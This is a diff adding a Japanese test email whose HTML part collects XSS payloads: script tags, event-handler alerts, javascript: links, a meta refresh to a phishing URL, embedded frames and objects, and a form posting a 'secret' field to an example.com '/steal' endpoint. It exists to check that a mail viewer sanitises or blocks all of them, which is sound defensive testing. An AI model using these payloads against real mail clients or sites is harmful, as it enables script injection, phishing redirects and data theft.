@@ -1,0 +1,79 @@
+From: "Security Test" <security-test@example.com>
+To: "Mail Viewer User" <user@example.com>
+Subject: [Security Test] XSS & Script Block Verification
+Date: Mon, 16 Nov 2026 14:30:00 +0900
+Message-ID: <security-xss-test-001@example.com>
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="boundary-security-test-001"
+
+--boundary-security-test-001
+Content-Type: text/plain; charset=UTF-8
+Content-Transfer-Encoding: 8bit
+
+これはメールビューアのセキュリティ防御（HTMLサニタイズ・CSPブロック）を確認するためのテスト用メールです。
+HTMLパートに各種スクリプトや危険なタグが含まれています。
+
+--boundary-security-test-001
+Content-Type: text/html; charset=UTF-8
+Content-Transfer-Encoding: 8bit
+
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="refresh" content="0;url=https://example.com/phishing">
+  <title>Security Test</title>
+  <link rel="stylesheet" href="https://example.com/evil.css">
+  <style>
+    @import url('https://example.com/import.css');
+    .test-box { border: 1px solid #ccc; padding: 12px; margin: 8px 0; }
+  </style>
+  <script>
+    alert('XSS: head script executed!');
+  </script>
+</head>
+<body onload="alert('XSS: body onload executed!')">
+  <h2>セキュリティ防御テストメール</h2>
+  <p>以下の各要素がすべて無害化・ブロックされていれば正常です（alertや外部通信が発生しないこと）。</p>
+
+  <div class="test-box">
+    <h3>1. script タグ</h3>
+    <script>alert('XSS: inline script executed!');</script>
+    <script src="https://example.com/evil.js"></script>
+    <p>↑ スクリプトが実行されなければ OK</p>
+  </div>
+
+  <div class="test-box">
+    <h3>2. イベントハンドラ属性 (onerror / onclick / onmouseover)</h3>
+    <img src="https://example.com/nonexistent.png" onerror="alert('XSS: img onerror executed!')" alt="トラッキング/onerrorテスト画像">
+    <button type="button" onclick="alert('XSS: onclick executed!')">クリックテスト</button>
+    <span onmouseover="alert('XSS: onmouseover executed!')">マウスオーバーテスト</span>
+  </div>
+
+  <div class="test-box">
+    <h3>3. javascript: スキーム</h3>
+    <p><a href="javascript:alert('XSS: javascript link executed!')">危険なリンク (javascript:)</a></p>
+    <p><a href="https://example.com/safe-check">通常リンク（リンク確認モーダルが出れば OK）</a></p>
+  </div>
+
+  <div class="test-box">
+    <h3>4. 埋め込みタグ (iframe / svg / object / embed)</h3>
+    <iframe src="https://example.com/frame.html" width="200" height="50"></iframe>
+    <svg onload="alert('XSS: svg onload executed!')" width="40" height="40">
+      <circle cx="20" cy="20" r="15" fill="red" />
+    </svg>
+    <object data="https://example.com/evil.swf"></object>
+    <embed src="https://example.com/evil.swf">
+  </div>
+
+  <div class="test-box">
+    <h3>5. form / meta refresh</h3>
+    <form action="https://example.com/steal" method="POST">
+      <input type="text" name="secret" value="test">
+      <button type="submit">送信テスト</button>
+    </form>
+  </div>
+</body>
+</html>
+
+--boundary-security-test-001--
